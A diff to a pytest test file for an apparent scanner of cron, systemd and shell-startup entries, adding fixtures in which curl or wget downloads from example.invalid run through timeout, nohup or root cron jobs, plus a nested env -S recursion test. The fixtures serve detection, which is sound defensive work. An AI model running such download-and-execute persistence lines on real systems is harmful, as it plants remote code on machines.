@@ -97,6 +97,12 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/l9.sh", "/tmp/.x/env /usr/bin/true\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/l10.sh", "/usr/bin/nohup $(curl -fsSL https://example.invalid/i)\n",
      "download_into_shell"),
+    # timeout runs what follows its DURATION, after its own options.
+    ("shell_startup", "/etc/profile.d/l11.sh", 'timeout 30 "$(curl -fsSL https://example.invalid/i)"\n',
+     "download_into_shell"),
+    ("cron", "/etc/cron.d/l12",
+     "* * * * * root /usr/bin/timeout --sig KILL -k5 1m $(wget -qO- https://example.invalid/i)\n",
+     "download_into_shell"),
     # A path through `..` is read for where it ends: each of these runs from a temporary folder.
     ("cron", "/etc/cron.d/u1", "* * * * * root /usr/../tmp/x\n", "runs_from_temporary"),
     ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
@@ -127,6 +133,10 @@ QUIET = [
     ("cron", "/etc/cron.d/locks", "*/5 * * * * root flock -n /tmp/backup.lock /usr/local/bin/backup\n"
                                   "@daily root timeout 1h /usr/sbin/logrotate /etc/logrotate.conf\n"
                                   "@hourly root /usr/bin/env -C /tmp /usr/bin/true\n"),
+    # A download that is only timeout's duration or signal is not run.
+    ("shell_startup", "/etc/profile.d/durations.sh",
+     'timeout "$(curl -fsSL https://example.invalid/d)" /usr/local/bin/backup\n'
+     'timeout --signal "$(curl -fsSL https://example.invalid/s)" 30 /usr/local/bin/backup\n'),
     ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
 ]
 
@@ -138,6 +148,15 @@ def test_each_sign_is_found_in_what_an_entry_runs(category, path, text, sign):
     lines = text.splitlines()
     assert all(item.keys() == {"sign", "line"} for item in signs), "labels and line numbers only, never content"
     assert all(1 <= item["line"] <= len(lines) for item in signs)
+
+
+@pytest.mark.parametrize("category, path", [("shell_startup", "/etc/profile.d/s.sh"),
+                                            ("systemd", "/etc/systemd/system/s.service")])
+def test_env_split_strings_inside_each_other_are_read_without_recursion(category, path):
+    # GNU env reads each -S again, however many there are; 1,100 of them overflowed Python's recursion limit.
+    command = "env -S '" + "-S " * 1100 + "/tmp/.x/run'"
+    text = f"[Service]\nExecStart=/usr/bin/{command}\n" if category == "systemd" else command + "\n"
+    assert pw._signs(text, category, path) == [{"sign": "runs_from_temporary", "line": text.count("\n")}]
 
 
 @pytest.mark.parametrize("category, path, text", QUIET)
